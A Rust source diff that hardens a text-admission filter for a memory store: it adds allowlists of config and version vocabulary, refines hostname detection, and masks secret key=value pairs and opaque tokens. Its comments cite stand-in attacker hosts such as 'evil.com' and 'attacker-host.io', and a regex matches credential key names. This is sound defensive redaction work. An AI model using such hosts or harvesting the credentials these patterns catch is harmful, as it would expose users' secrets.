@@ -5,7 +5,9 @@
 //! inner strings are private to this module, so no un-admitted text can reach a
 //! candidate's `subject`, `qualifier`, `narrative_summary`, or `own_details`.
 use super::lines::cut;
-use super::tripwire::{is_placeholder_value, is_plain_alpha_words, is_unpronounceable_alpha};
+use super::tripwire::{
+    detect as tripwire_detect, is_placeholder_value, is_plain_alpha_words, is_unpronounceable_alpha,
+};
 use evo_storage::memory::signal::{nfkc, normalize_path};
 use regex_automata::{meta, util::syntax};
 use std::fmt;
@@ -614,6 +616,211 @@ const REVERSE_DOMAIN_PREFIXES: &[&str] = &[
     "it", "jp", "kr", "mil", "net", "nl", "org", "ru", "se", "uk",
 ];
 
+/// Fixed allowlist of generic configuration basenames permitted in
+/// `<stem>.<env_or_locale>.<ext>` filenames (e.g. `compose.dev.yaml`,
+/// `build.prod.sh`, `messages.de.json`). Non-allowlisted stems such as
+/// `evil.dev.yaml` or `attacker-host.io.yaml` are treated as hostnames.
+const COMMON_CONFIG_STEMS: &[&str] = &[
+    "ansible",
+    "app",
+    "application",
+    "astro",
+    "babel",
+    "build",
+    "cargo",
+    "chart",
+    "ci",
+    "client",
+    "cmake",
+    "compose",
+    "config",
+    "database",
+    "db",
+    "deploy",
+    "deployment",
+    "docker",
+    "docker-compose",
+    "dockerfile",
+    "envoy",
+    "eslint",
+    "flake8",
+    "gradle",
+    "grafana",
+    "helm",
+    "i18n",
+    "ingress",
+    "jest",
+    "kafka",
+    "kustomize",
+    "locale",
+    "locales",
+    "log",
+    "logger",
+    "logging",
+    "makefile",
+    "manifest",
+    "maven",
+    "messages",
+    "mypy",
+    "next",
+    "nginx",
+    "nuxt",
+    "openapi",
+    "package",
+    "params",
+    "pipeline",
+    "postcss",
+    "prettier",
+    "prometheus",
+    "pyproject",
+    "pytest",
+    "queue",
+    "redis",
+    "release",
+    "rollup",
+    "routes",
+    "ruff",
+    "schema",
+    "server",
+    "service",
+    "settings",
+    "strings",
+    "svelte",
+    "swagger",
+    "tailwind",
+    "terraform",
+    "tox",
+    "translations",
+    "tsconfig",
+    "values",
+    "vars",
+    "vite",
+    "vitest",
+    "webpack",
+    "worker",
+    "workflow",
+];
+
+/// Closed middle qualifiers permitted after a `COMMON_CONFIG_STEMS` basename
+/// (environments and ISO 639-1 locales). Network TLDs such as `.io` or `.zz`
+/// are never permitted here.
+const CONFIG_MIDDLE_QUALIFIERS: &[&str] = &[
+    "base",
+    "beta",
+    "build",
+    "canary",
+    "ci",
+    "common",
+    "de",
+    "debug",
+    "default",
+    "defaults",
+    "dev",
+    "development",
+    "en",
+    "es",
+    "example",
+    "fr",
+    "it",
+    "ja",
+    "ko",
+    "local",
+    "nl",
+    "override",
+    "pl",
+    "preview",
+    "prod",
+    "production",
+    "pt",
+    "qa",
+    "release",
+    "ru",
+    "sample",
+    "sandbox",
+    "stage",
+    "staging",
+    "sv",
+    "template",
+    "test",
+    "testing",
+    "uat",
+    "zh",
+];
+
+/// Structural file qualifiers permitted in `<plain_ident>.<qual>.<ext>`
+/// filenames (e.g. `auth.spec.ts`, `index.d.ts`, `app.module.css`, `pkg.tar.gz`).
+const STRUCTURAL_FILE_QUALIFIERS: &[&str] = &[
+    "bak",
+    "bench",
+    "bundle",
+    "chunk",
+    "cjs",
+    "config",
+    "d",
+    "e2e",
+    "esm",
+    "fixture",
+    "gen",
+    "generated",
+    "iife",
+    "integration",
+    "min",
+    "mock",
+    "module",
+    "orig",
+    "pb",
+    "rc",
+    "spec",
+    "stories",
+    "story",
+    "stub",
+    "tar",
+    "test",
+    "tests",
+    "type",
+    "types",
+    "umd",
+    "unit",
+];
+
+/// Closed prerelease / qualifier vocabulary for strict version numbers
+/// (`1.2.3-rc1`, `2.0.0-SNAPSHOT`, `3.1.0.Final`, `33.2.1-jre`, `33.2.1-android`).
+const VERSION_PRERELEASE_TAGS: &[&str] = &[
+    "a",
+    "alpha",
+    "android",
+    "b",
+    "beta",
+    "build",
+    "canary",
+    "cr",
+    "dev",
+    "ea",
+    "final",
+    "ga",
+    "hotfix",
+    "jdk",
+    "jre",
+    "lts",
+    "m",
+    "milestone",
+    "next",
+    "nightly",
+    "patch",
+    "post",
+    "pre",
+    "preview",
+    "r",
+    "rc",
+    "release",
+    "rev",
+    "sec",
+    "snapshot",
+    "sp",
+    "sr",
+    "u",
+];
+
 /// Ambiguous short TLDs that often appear as object attributes (`self.io`,
 /// `config.dev`, `std.io`, `req.app`, `test.run`, `node.to`, `obj.page`, etc.).
 const AMBIGUOUS_TWO_LABEL_TLDS: &[&str] = &[
@@ -746,7 +953,7 @@ fn compiled() -> &'static CompiledPatterns {
             ),
         ],
         key_value_secret: compile_ascii(
-            r"(?i:\b[A-Za-z0-9_.-]*(?:pass(?:word)?|pwd|secret|token|api[_-]?key|access[_-]?key|auth(?:orization)?|credential|bearer|private[_-]?key|signature)[A-Za-z0-9_.-]*)[ \t]*(?:[:=][ \t]*|[ \t]+(?i:bearer|basic|token|api-?key)[ \t]+)(?P<quote>[\x22\x27`]?)(?P<value>[^\s\x22\x27`,;)}\]]{6,})",
+            r"(?i:\b[A-Za-z0-9_.-]+)[ \t]*(?:[:=][ \t]*|[ \t]+(?i:bearer|basic|token|api-?key)[ \t]+)(?P<quote>[\x22\x27`]?)(?P<value>[^\s\x22\x27`,;)}\]]+)",
         ),
         hex_pairs: compile_ascii(
             r"(?:^|[^0-9A-Za-z_])(?P<value>(?:[0-9A-Fa-f]{2}[: -]){3,}[0-9A-Fa-f]{2})(?:[^0-9A-Za-z_]|\z)",
@@ -876,6 +1083,89 @@ fn has_bare_host_or_scoped(text: &str) -> bool {
             }
         }
     }
+    // Also catch dotted host-like values assigned with `=` (e.g.
+    // `HOSTNAME=evil-corp.zz`, `HOST=corp.zz`), whose tail is neither a known
+    // file extension nor a strict version number.
+    for word in text.split_whitespace() {
+        let trimmed = word.trim_matches(|c: char| {
+            matches!(
+                c,
+                '"' | '\'' | '`' | '(' | ')' | '[' | ']' | '{' | '}' | ',' | ';'
+            )
+        });
+        if let Some((lhs, rhs)) = trimmed.split_once('=')
+            && !lhs.is_empty()
+            && !rhs.is_empty()
+            && !lhs.ends_with(['=', '!', '<', '>'])
+            && !rhs.starts_with('=')
+            && is_dotted_value_host(rhs)
+        {
+            return true;
+        }
+    }
+    false
+}
+
+/// Whether `val` (the value side of a command arg or `key=value`) contains `.`
+/// and is neither a known file extension (with safe multi-dot stem), a strict
+/// version number, a strict coordinate, nor a protected placeholder — so by
+/// rule it must be treated as a hostname (e.g. `evil-corp.zz`).
+fn is_dotted_value_host(val: &str) -> bool {
+    let clean = val.trim_matches(|c: char| matches!(c, '"' | '\'' | '`' | ',' | ';'));
+    if clean.is_empty()
+        || !clean.contains('.')
+        || is_protected_placeholder(clean)
+        || is_placeholder_value(clean)
+        || is_version_or_pure_digits(clean)
+        || is_strict_coordinate_syntax(clean)
+    {
+        return false;
+    }
+    // Relative path prefixes `./` / `../`, Go `/...`, and `.` alone are not hosts.
+    if matches!(clean, "." | ".." | "./" | "../") || clean.ends_with("/...") {
+        return false;
+    }
+    let body = clean
+        .strip_prefix("./")
+        .or_else(|| clean.strip_prefix("../"))
+        .unwrap_or(clean);
+    let body = body.strip_suffix('/').unwrap_or(body);
+    // Split on `::` first (e.g. pytest `tests/test_auth.py::test_login`), then
+    // inspect each `/` segment that contains `.` (excluding leading dot of
+    // dotfiles like `.gitignore` or `.eslintrc.json`).
+    for colon_part in body.split("::") {
+        for raw_seg in colon_part.split('/') {
+            let seg = raw_seg.trim_start_matches('.');
+            if seg.is_empty() || !seg.contains('.') {
+                continue;
+            }
+            // Strip optional `:line[:col]` for source locations (`src/a.rs:12:4`).
+            let base = match seg.split_once(':') {
+                Some((head, tail))
+                    if !tail.is_empty()
+                        && tail.trim_end_matches(':').split(':').all(|p| {
+                            !p.is_empty() && (p == "<n>" || p.bytes().all(|b| b.is_ascii_digit()))
+                        }) =>
+                {
+                    head
+                }
+                _ => seg,
+            };
+            if base.is_empty() || !base.contains('.') || is_version_or_pure_digits(base) {
+                continue;
+            }
+            // Must have a known file extension AND pass multi-dot host check.
+            let Some((stem, ext)) = base.rsplit_once('.') else {
+                return true;
+            };
+            if stem.is_empty() || !CODE_EXTENSIONS.contains(&ext.to_ascii_lowercase().as_str()) {
+                return true;
+            }
+            if stem.contains('.') && is_embedded_filename_host(stem) {
+                return true;
+            }
+        }
+    }
     false
 }
 
@@ -956,8 +1246,13 @@ fn segment_is_bare_host(seg: &str, top_level: bool) -> bool {
             .next()
             .is_some_and(|b| b.is_ascii_alphabetic() || b == b'_')
     });
-    // Reverse domain with `:artifact` (e.g. `org.example:ingest-core:6.17.15`).
-    if has_non_digit_colon && is_reverse_domain_prefix(candidate) {
+    // Reverse domain with `:artifact` (e.g. `org.example:ingest-core:6.17.15`),
+    // provided the suffix after the reverse-domain prefix is not itself a bare
+    // hostname (e.g. `org.evil-corp.zz:auth-core:1.10.18`).
+    if has_non_digit_colon
+        && is_reverse_domain_prefix(candidate)
+        && !reverse_domain_suffix_is_host(candidate)
+    {
         return false;
     }
     // `file.ext:line` where `.ext` is a code extension is not a host, EXCEPT
@@ -994,59 +1289,54 @@ fn segment_is_bare_host(seg: &str, top_level: bool) -> bool {
 }
 
 fn is_embedded_filename_host(stem: &str) -> bool {
-    if !is_bare_hostname(stem, false, false) {
+    let stem = stem.trim_end_matches('.');
+    if !stem.contains('.') {
         return false;
     }
-    let labels: Vec<&str> = stem.trim_end_matches('.').split('.').collect();
-    if labels.len() >= 3 {
+    let labels: Vec<&str> = stem.split('.').collect();
+    if labels.len() < 2 {
+        return false;
+    }
+    // Every label must look like a plain identifier/domain label; empty or
+    // malformed dots fail closed.
+    if labels.iter().any(|l| {
+        l.is_empty()
+            || !l
+                .bytes()
+                .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'-' | b'_'))
+    }) {
         return true;
     }
-    let tld = labels.last().copied().unwrap_or("").to_ascii_lowercase();
-    matches!(
-        tld.as_str(),
-        "com"
-            | "net"
-            | "org"
-            | "edu"
-            | "gov"
-            | "mil"
-            | "int"
-            | "example"
-            | "invalid"
-            | "localhost"
-            | "internal"
-            | "arpa"
-            | "xyz"
-            | "top"
-            | "site"
-            | "online"
-            | "club"
-            | "info"
-            | "biz"
-            | "cloud"
-            | "tech"
-            | "store"
-            | "shop"
-            | "live"
-            | "link"
-            | "click"
-            | "host"
-            | "space"
-            | "website"
-            | "services"
-            | "solutions"
-            | "systems"
-            | "network"
-            | "digital"
-            | "domains"
-            | "download"
-            | "email"
-            | "press"
-            | "agency"
-            | "corp"
-            | "icu"
-            | "zone"
-    )
+    let first = labels[0].to_ascii_lowercase();
+    let last = labels[labels.len() - 1].to_ascii_lowercase();
+    // 2-label structural filename qualifier (`auth.spec.ts`, `index.d.ts`,
+    // `app.module.css`, `service.pb.go`, `pkg.tar.gz`) is permitted when the
+    // first label is a plain non-host word.
+    if labels.len() == 2
+        && STRUCTURAL_FILE_QUALIFIERS.contains(&last.as_str())
+        && !is_opaque_secret_token(labels[0])
+    {
+        return false;
+    }
+    // `<common_config_stem>.<env_or_locale>.<ext>` (e.g. `compose.dev.yaml`,
+    // `build.prod.sh`, `messages.de.json`, `compose.dev.override.yaml`): only
+    // allowlisted generic config basenames paired with closed env/locale
+    // qualifiers pass; `.io`, `.zz`, `evil.dev.yaml`, `attacker-host.io.yaml`
+    // are all treated as hostnames.
+    if COMMON_CONFIG_STEMS.contains(&first.as_str())
+        && labels[1..]
+            .iter()
+            .all(|l| CONFIG_MIDDLE_QUALIFIERS.contains(&l.to_ascii_lowercase().as_str()))
+    {
+        return false;
+    }
+    // Any remaining multi-dot stem before a code/config extension is treated
+    // as an embedded hostname unless it is a benign reverse-domain source path
+    // starting with `com.` / `org.` (handled elsewhere) or a pure version stem.
+    if is_version_or_pure_digits(stem) {
+        return false;
+    }
+    true
 }
 
 fn is_reverse_domain_prefix(host: &str) -> bool {
@@ -1056,6 +1346,24 @@ fn is_reverse_domain_prefix(host: &str) -> bool {
     };
     let rest: Vec<&str> = parts.collect();
     !rest.is_empty() && REVERSE_DOMAIN_PREFIXES.contains(&first)
+}
+
+/// Whether the labels after a reverse-domain prefix (`org.<suffix>`) contain a
+/// bare hostname such as `evil-corp.zz`, `evil.example`, or `attacker-host.io`.
+fn reverse_domain_suffix_is_host(host: &str) -> bool {
+    let Some((_, suffix)) = host.split_once('.') else {
+        return false;
+    };
+    if !suffix.contains('.') {
+        return false;
+    }
+    if is_bare_hostname(suffix, false, false) {
+        return true;
+    }
+    let labels: Vec<&str> = suffix.split('.').collect();
+    labels
+        .windows(2)
+        .any(|w| is_bare_hostname(&format!("{}.{}", w[0], w[1]), false, false))
 }
 
 /// Whether `host` is a bare DNS hostname (excluding reverse domains, 2-label
@@ -1130,6 +1438,18 @@ fn is_bare_hostname(host: &str, has_path_or_port: bool, has_non_digit_colon: boo
         && !HOST_TLDS.contains(&tld.as_str())
     {
         return false;
+    }
+
+    // Hyphenated DNS-shaped hostname with an arbitrary 2-letter ccTLD or
+    // non-extension tail (e.g. `evil-corp.zz`): hyphenated labels are never
+    // code attribute accesses (`a-b.zz` is invalid syntax for attribute lookup).
+    if !CODE_EXTENSIONS.contains(&tld.as_str())
+        && labels[..labels.len() - 1].iter().any(|l| l.contains('-'))
+        && tld.len() >= 2
+        && tld.len() <= 12
+        && tld_raw.bytes().all(|b| b.is_ascii_lowercase())
+    {
+        return true;
     }
 
     if !HOST_TLDS.contains(&tld.as_str()) {
@@ -1532,6 +1852,134 @@ fn is_protected_placeholder(tok: &str) -> bool {
         || (tok.starts_with('<') && tok.ends_with('>'))
 }
 
+/// Whether `seg` is a strict prerelease / qualifier tag segment: pure digits
+/// (<= 8), an exact closed prerelease tag (`alpha`, `beta`, `rc`, `snapshot`,
+/// `final`, `m`, `ga`, `jre`, `android`, ...), or `<closed_tag><1..4 digits>`.
+fn is_strict_version_tag_seg(seg: &str) -> bool {
+    if seg.is_empty() || seg.len() > 16 {
+        return false;
+    }
+    if seg.len() <= 8 && seg.bytes().all(|b| b.is_ascii_digit()) {
+        return true;
+    }
+    let head = seg.trim_end_matches(|c: char| c.is_ascii_digit());
+    let digits = seg.len() - head.len();
+    !head.is_empty()
+        && digits <= 4
+        && head.bytes().all(|b| b.is_ascii_alphabetic())
+        && VERSION_PRERELEASE_TAGS.contains(&head.to_ascii_lowercase().as_str())
+}
+
+/// Whether `tok` is a strict version number starting with an ASCII digit
+/// (used for Maven/Gradle coordinate version segments: `1.10.18`, `1.2.3-rc1`,
+/// `2.0.0-SNAPSHOT`, `3.1.0.Final`, `33.2.1-jre`).
+fn is_strict_coordinate_version(tok: &str) -> bool {
+    if tok.is_empty() || tok.len() > 32 || !tok.bytes().next().is_some_and(|b| b.is_ascii_digit()) {
+        return false;
+    }
+    is_strict_semver_core(tok)
+}
+
+fn is_strict_semver_core(core: &str) -> bool {
+    let (core_no_build, build) = match core.split_once('+') {
+        Some((c, b)) => (c, Some(b)),
+        None => (core, None),
+    };
+    let (main_part, pre) = match core_no_build.split_once('-') {
+        Some((m, p)) => (m, Some(p)),
+        None => (core_no_build, None),
+    };
+    let nums: Vec<&str> = main_part.split('.').collect();
+    let numeric_prefix = nums
+        .iter()
+        .take_while(|n| !n.is_empty() && n.len() <= 8 && n.bytes().all(|b| b.is_ascii_digit()))
+        .count();
+    let main_ok = (nums.len() >= 2 && nums.len() <= 4 && numeric_prefix == nums.len())
+        || (nums.len() >= 3
+            && nums.len() <= 5
+            && numeric_prefix == nums.len() - 1
+            && is_strict_version_tag_seg(nums[nums.len() - 1]));
+    if !main_ok {
+        return false;
+    }
+    let tag_ok = |tag: &str| {
+        !tag.is_empty() && tag.len() <= 24 && tag.split(['.', '-']).all(is_strict_version_tag_seg)
+    };
+    pre.is_none_or(tag_ok) && build.is_none_or(tag_ok)
+}
+
+/// Whether `tok` is a strict 3- or 4-segment dependency coordinate:
+/// `<dotted.lowercase.group>:<plain-artifact>:<digit-version>[:<classifier>]`.
+/// Two-segment `a:b` is never a coordinate.
+fn is_strict_coordinate_syntax(tok: &str) -> bool {
+    if tok.len() > PATH_MAX_BYTES
+        || !tok.is_ascii()
+        || !tok.contains(':')
+        || tok.contains("::")
+        || tok.starts_with(':')
+        || tok.ends_with(':')
+        || tok.contains('/')
+    {
+        return false;
+    }
+    let parts: Vec<&str> = tok.split(':').collect();
+    if parts.len() != 3 && parts.len() != 4 {
+        return false;
+    }
+    // Segment 0: dotted lowercase words (e.g. `org.example`, `com.acme.auth`).
+    let group = parts[0];
+    if !group.contains('.') {
+        return false;
+    }
+    let group_labels: Vec<&str> = group.split('.').collect();
+    if group_labels.len() < 2
+        || !group_labels.iter().all(|l| {
+            !l.is_empty()
+                && l.len() <= 32
+                && l.bytes().next().is_some_and(|b| b.is_ascii_lowercase())
+                && l.bytes()
+                    .last()
+                    .is_some_and(|b| b.is_ascii_lowercase() || b.is_ascii_digit())
+                && l.bytes()
+                    .all(|b| b.is_ascii_lowercase() || b.is_ascii_digit() || b == b'-')
+                && is_plain_command_word(l)
+        })
+    {
+        return false;
+    }
+    // Require a reverse-domain prefix so a bare hostname like `evil.com:lib:1.2.3`
+    // is never mistaken for a Maven groupId, and reject 3+ label groups ending
+    // in a public host TLD (e.g. `org.evil.com:lib:1.2.3`).
+    if !REVERSE_DOMAIN_PREFIXES.contains(&group_labels[0]) {
+        return false;
+    }
+    if reverse_domain_suffix_is_host(group) {
+        return false;
+    }
+    if group_labels.len() >= 3 && HOST_TLDS.contains(&group_labels[group_labels.len() - 1]) {
+        return false;
+    }
+    // Segment 1: plain artifact word.
+    if !is_plain_command_word(parts[1]) {
+        return false;
+    }
+    // Segment 2: strict digit-starting version number.
+    if !is_strict_coordinate_version(parts[2]) {
+        return false;
+    }
+    // Optional segment 3: plain lowercase packaging / classifier (e.g. `jar`, `sources`).
+    if let Some(&classifier) = parts.get(3)
+        && (!is_plain_command_word(classifier)
+            || is_secret_key_name(classifier)
+            || !classifier
+                .bytes()
+                .all(|b| b.is_ascii_lowercase() || b.is_ascii_digit() || b == b'-'))
+    {
+        return false;
+    }
+    true
+}
+
 fn is_version_or_pure_digits(tok: &str) -> bool {
     if tok.is_empty() {
         return false;
@@ -1551,75 +1999,55 @@ fn is_version_or_pure_digits(tok: &str) -> bool {
             return true;
         }
     }
-    // Semver / dotted version: `v?1.2.3(-alpha.1|+build.1|.Final)?`
-    let core = tok.strip_prefix(['v', 'V']).unwrap_or(tok);
-    let (core_no_build, build) = match core.split_once('+') {
-        Some((c, b)) => (c, Some(b)),
-        None => (core, None),
-    };
-    let (main_part, pre) = match core_no_build.split_once('-') {
-        Some((m, p)) => (m, Some(p)),
-        None => (core_no_build, None),
-    };
-    let is_version_tag_seg = |seg: &str| {
-        if seg.is_empty() || seg.len() > 16 {
-            return false;
-        }
-        if seg.bytes().all(|b| b.is_ascii_digit()) || is_plain_alpha_words(seg) {
+    if tok.len() == 8 {
+        let b = tok.as_bytes();
+        if b[2] == b':'
+            && b[5] == b':'
+            && b[..2].iter().all(u8::is_ascii_digit)
+            && b[3..5].iter().all(u8::is_ascii_digit)
+            && b[6..8].iter().all(u8::is_ascii_digit)
+        {
             return true;
         }
-        // Short prerelease tag like `rc1`, `alpha2`, `beta12`, `b3`.
-        let head = seg.trim_end_matches(|c: char| c.is_ascii_digit());
-        let digits = seg.len() - head.len();
-        !head.is_empty()
-            && digits > 0
-            && digits <= 4
-            && head.bytes().all(|b| b.is_ascii_alphabetic())
-            && is_plain_alpha_words(head)
-    };
-    let nums: Vec<&str> = main_part.split('.').collect();
-    let numeric_prefix = nums
-        .iter()
-        .take_while(|n| !n.is_empty() && n.bytes().all(|b| b.is_ascii_digit()))
-        .count();
-    let main_ok = (nums.len() >= 2 && nums.len() <= 4 && numeric_prefix == nums.len())
-        || (nums.len() >= 3
-            && nums.len() <= 5
-            && numeric_prefix == nums.len() - 1
-            && is_version_tag_seg(nums[nums.len() - 1]));
-    if main_ok {
-        let tag_ok = |tag: &str| {
-            !tag.is_empty() && tag.len() <= 24 && tag.split(['.', '-']).all(is_version_tag_seg)
-        };
-        return pre.is_none_or(tag_ok) && build.is_none_or(tag_ok);
     }
-    false
+    // Semver / dotted version: `v?1.2.3(-alpha.1|+build.1|.Final)?`
+    let core = tok.strip_prefix(['v', 'V']).unwrap_or(tok);
+    is_strict_semver_core(core)
 }
 
-/// Whether `val` is a `:`-separated dependency coordinate tail whose segments
-/// are all version numbers / pure digits or ordinary plain words (e.g.
-/// `1.10.18.`, `1.10.18:`, `1.10.18:jar`, `auth-core:1.10.18`).
-fn is_dependency_coord_tail(val: &str) -> bool {
-    let trimmed = val.trim_end_matches(['.', ':']);
-    if trimmed.is_empty() {
+fn surrounding_whitespace_token(text: &str, start: usize, end: usize) -> &str {
+    let bytes = text.as_bytes();
+    let mut s = start;
+    while s > 0 && !bytes[s - 1].is_ascii_whitespace() {
+        s -= 1;
+    }
+    let mut e = end;
+    while e < bytes.len() && !bytes[e].is_ascii_whitespace() {
+        e += 1;
+    }
+    text[s..e].trim_matches(|c: char| {
+        matches!(
+            c,
+            '"' | '\'' | '`' | '(' | ')' | '[' | ']' | '{' | '}' | ',' | ';' | '.' | ':'
+        )
+    })
+}
+
+fn is_pascal_exception_header(key: &str, whole_prefix: &str, val: &str) -> bool {
+    if !(key.ends_with("Error") || key.ends_with("Exception")) {
         return false;
     }
-    if is_version_or_pure_digits(trimmed) {
-        return true;
-    }
-    if !trimmed.contains(':') {
+    if whole_prefix.contains('=') || !whole_prefix.contains(':') {
         return false;
     }
-    let parts: Vec<&str> = trimmed.split(':').collect();
-    parts.len() <= 4
-        && parts.iter().any(|p| is_version_or_pure_digits(p))
-        && parts.iter().all(|p| {
-            !p.is_empty()
-                && !is_opaque_secret_token(p)
-                && !compiled().vendor_prefix_frag.is_match(p)
-                && !(compiled().hex_long.is_match(p) && !p.bytes().all(|b| b.is_ascii_digit()))
-                && (is_version_or_pure_digits(p) || is_plain_command_word(p))
-        })
+    // Require whitespace after `:` (`AuthError: invalid ...`), and still mask
+    // if the immediate value itself is an opaque secret or hex/vendor token.
+    let after_colon = whole_prefix.rsplit_once(':').map_or("", |(_, tail)| tail);
+    !after_colon.is_empty()
+        && after_colon.bytes().all(|b| b == b' ' || b == b'\t')
+        && !is_opaque_secret_token(val)
+        && !compiled().vendor_prefix_frag.is_match(val)
+        && !(compiled().hex_long.is_match(val) && !val.bytes().all(|b| b.is_ascii_digit()))
 }
 
 fn mask_key_values(text: &str, re: &meta::Regex) -> String {
@@ -1639,16 +2067,31 @@ fn mask_key_values(text: &str, re: &meta::Regex) -> String {
         };
         let val = &text[val_span.start..val_span.end];
         let whole_prefix = &text[whole.start()..val_span.start];
-        at = val_span.end.max(whole.start() + 1);
-        if is_protected_placeholder(val)
-            || is_placeholder_value(val)
-            || is_version_or_pure_digits(val)
-            || is_plain_alpha_words(val)
-            || is_line_col_or_code_path(whole_prefix, val)
-            || is_dependency_coord_tail(val)
-        {
+        let key = whole_prefix
+            .split([':', '=', ' ', '\t', '"', '\'', '`'])
+            .next()
+            .unwrap_or("");
+        if !is_secret_key_name(key) {
+            // Advance to `val_span.start` (not `val_span.end`) so a non-secret
+            // prefix like `error: password: hunter2:1` does not swallow
+            // `password:` as `error`'s value.
+            at = val_span.start.max(whole.start() + 1);
             continue;
         }
+        if is_protected_placeholder(val)
+            || is_placeholder_value(val)
+            || is_code_file_line_location(key, val)
+            || is_pascal_exception_header(key, whole_prefix, val)
+            || is_strict_coordinate_syntax(surrounding_whitespace_token(
+                text,
+                whole.start(),
+                val_span.end,
+            ))
+        {
+            at = val_span.start.max(whole.start() + 1);
+            continue;
+        }
+        at = val_span.end.max(whole.start() + 1);
         out.push_str(&text[copied..val_span.start]);
         out.push_str("<opaque>");
         copied = val_span.end;
@@ -1657,26 +2100,14 @@ fn mask_key_values(text: &str, re: &meta::Regex) -> String {
     out
 }
 
-fn is_line_col_or_code_path(prefix: &str, val: &str) -> bool {
-    // `file.ext:123:45` where the key name is actually a filename and `val` is line:col.
-    let key = prefix
-        .trim_end()
-        .trim_end_matches([':', '=', '"', '\'', '`']);
+fn is_code_file_line_location(key: &str, val: &str) -> bool {
+    // `file.ext:123:45` where the key name is actually a filename and `val` is line[:col].
     if let Some((_, ext)) = key.rsplit_once('.')
         && CODE_EXTENSIONS.contains(&ext.to_ascii_lowercase().as_str())
         && val
             .trim_end_matches(':')
             .split(':')
-            .all(|p| !p.is_empty() && p.bytes().all(|b| b.is_ascii_digit()))
-    {
-        return true;
-    }
-    // `val` is a benign relative source path like `src/v2/auth.rs` or `a/b.py:12`.
-    let path_head = val.split(':').next().unwrap_or(val);
-    if path_head.contains('/')
-        && let Some((_, ext)) = path_head.rsplit_once('.')
-        && CODE_EXTENSIONS.contains(&ext.to_ascii_lowercase().as_str())
-        && !is_opaque_secret_token(path_head)
+            .all(|p| !p.is_empty() && (p == "<n>" || p.bytes().all(|b| b.is_ascii_digit())))
     {
         return true;
     }
@@ -1800,6 +2231,18 @@ fn mask_opaque_tokens(text: &str) -> String {
             }
             let start = i;
             while i < bytes.len() && is_opaque_token_byte(bytes[i]) {
+                // Stop before a `key=value` separator (`=` followed by a
+                // non-`=` token byte) so values like `V=aB3d/Xy9Qk2Lm` are
+                // inspected independently after `=`. Trailing base64 padding
+                // (`=` or `==` at end of token) stays attached.
+                if bytes[i] == b'='
+                    && i > start
+                    && bytes.get(i + 1).is_some_and(|&next| {
+                        next != b'=' && (is_opaque_token_byte(next) || next == b'/')
+                    })
+                {
+                    break;
+                }
                 i += 1;
             }
             let tok = &text[start..i];
@@ -1856,7 +2299,8 @@ const COMMON_PATH_DIRS: &[&str] = &[
 ];
 
 /// Detect a slash-containing base64/AWS-style secret token starting at `start`
-/// (e.g. `wJalrXUt/K7MDENG/bPxRfiCY9kLmN2pQrStUvWx`) without touching source paths.
+/// (e.g. `aB3d/Xy9Qk2Lm`, `wJalrXUt/K7MD.ENGbPx`,
+/// `wJalrXUt/K7MDENG/bPxRfiCY9kLmN2pQrStUvWx`) without touching source paths.
 fn slash_base64_secret_end(text: &str, start: usize) -> Option<usize> {
     let bytes = text.as_bytes();
     if start > 0 && matches!(bytes[start - 1], b'/' | b'.') {
@@ -1864,16 +2308,27 @@ fn slash_base64_secret_end(text: &str, start: usize) -> Option<usize> {
     }
     let mut end = start;
     while end < bytes.len()
-        && (bytes[end].is_ascii_alphanumeric() || matches!(bytes[end], b'+' | b'/' | b'='))
+        && (bytes[end].is_ascii_alphanumeric() || matches!(bytes[end], b'+' | b'/' | b'=' | b'.'))
     {
         end += 1;
     }
+    // Trim trailing sentence/field punctuation dots.
+    while end > start && bytes[end - 1] == b'.' {
+        end -= 1;
+    }
     let tok = &text[start..end];
-    if tok.len() < 20 || !tok.contains('/') {
+    if tok.len() < 12 || !tok.contains('/') {
         return None;
     }
-    // If immediately followed by `.ext` or another path char, treat as path.
-    if end < bytes.len() && matches!(bytes[end], b'.' | b'_' | b'-') {
+    // If the token ends with a known code extension (`.rs`, `.py`, `.yaml`),
+    // leave it for normal path/host admission rather than base64 masking.
+    if let Some((_, ext)) = tok.rsplit_once('.')
+        && CODE_EXTENSIONS.contains(&ext.to_ascii_lowercase().as_str())
+    {
+        return None;
+    }
+    // If immediately followed by an underscore/hyphen path continuation, skip.
+    if end < bytes.len() && matches!(bytes[end], b'_' | b'-') {
         return None;
     }
     let slash_count = tok.bytes().filter(|&b| b == b'/').count();
@@ -1897,17 +2352,22 @@ fn slash_base64_secret_end(text: &str, start: usize) -> Option<usize> {
     if classes < 3 {
         return None;
     }
-    let stripped: String = tok.chars().filter(|&c| c != '/').collect();
+    let stripped: String = tok.chars().filter(|&c| c != '/' && c != '.').collect();
     is_opaque_secret_token(&stripped).then_some(end)
 }
 
-/// Whether `tok` (>= 12 chars) looks like an opaque credential / random token:
-/// mean word-piece length < 2.6, OR >= 3 digit groups, OR unpronounceable.
+/// Whether `tok` looks like an opaque credential / random token:
+/// - for tokens >= 12 chars: mean word-piece length < 2.6, OR >= 3 digit groups
+///   (excluding strict version segments), OR unpronounceable alpha;
+/// - for shorter tokens >= 6 chars: unpronounceable 6+ consecutive consonant
+///   runs (e.g. `qzxvkjw`), or >= 8 chars with 3 classes, >= 2 digit groups,
+///   and mean piece length < 2.2 (e.g. `Xy9Qk2Lm`).
+///
 /// Versions, pure digits, and ordinary plain-word filenames/identifiers are
 /// exempt.
 pub(super) fn is_opaque_secret_token(tok: &str) -> bool {
     let tok = tok.trim_matches('.');
-    if tok.len() < 12 {
+    if tok.len() < 6 {
         return false;
     }
     if is_version_or_pure_digits(tok) || is_protected_placeholder(tok) {
@@ -1925,19 +2385,49 @@ pub(super) fn is_opaque_secret_token(tok: &str) -> bool {
     {
         return false;
     }
-    // Count digit groups (maximal contiguous runs of ASCII digits).
-    let mut digit_groups = 0usize;
-    let mut in_digits = false;
-    for b in tok.bytes() {
-        if b.is_ascii_digit() {
-            if !in_digits {
-                digit_groups += 1;
-                in_digits = true;
+    // Short unpronounceable consonant-only gibberish (e.g. `qzxvkjw`, 7 chars).
+    if tok.len() < 12 {
+        if tok.bytes().all(|b| b.is_ascii_alphabetic()) {
+            let distinct: std::collections::BTreeSet<u8> =
+                tok.bytes().map(|b| b.to_ascii_lowercase()).collect();
+            if distinct.len() >= 4 && max_consecutive_consonants(tok) >= 6 {
+                return true;
             }
-        } else {
-            in_digits = false;
         }
+        if tok.len() >= 8 {
+            let mut dgroups = 0usize;
+            let mut in_d = false;
+            for b in tok.bytes() {
+                if b.is_ascii_digit() {
+                    if !in_d {
+                        dgroups += 1;
+                        in_d = true;
+                    }
+                } else {
+                    in_d = false;
+                }
+            }
